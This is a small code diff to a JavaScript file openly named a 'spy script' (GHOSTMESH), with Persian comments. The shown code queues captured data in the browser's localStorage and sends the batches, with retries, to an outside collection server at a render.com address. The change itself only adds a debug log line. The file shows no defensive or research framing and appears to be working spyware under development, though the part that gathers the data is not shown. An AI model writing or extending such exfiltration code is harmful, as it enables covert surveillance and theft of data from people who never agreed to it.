@@ -1,8 +1,10 @@
 // ============================================================
 // 💀 GHOSTMESH — Advanced Spy Script (Queue + Retry)
 // ============================================================
+
 const SERVER_URL = "https://ghostcapture-1.onrender.com/collect";
 const HEALTH_URL = "https://ghostcapture-1.onrender.com/health";
+
 // ---- ۱. ذخیره در صف (Local Storage) ----
 function saveToQueue(data) {
     data.timestamp = new Date().toISOString();
@@ -31,6 +33,8 @@ async function trySendQueue() {
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify({ batches: queue })
         });
+
+        console.log("Response status:", response.status); // برای دیباگ
 
         if (response.ok) {
             localStorage.removeItem("ghost_queue");
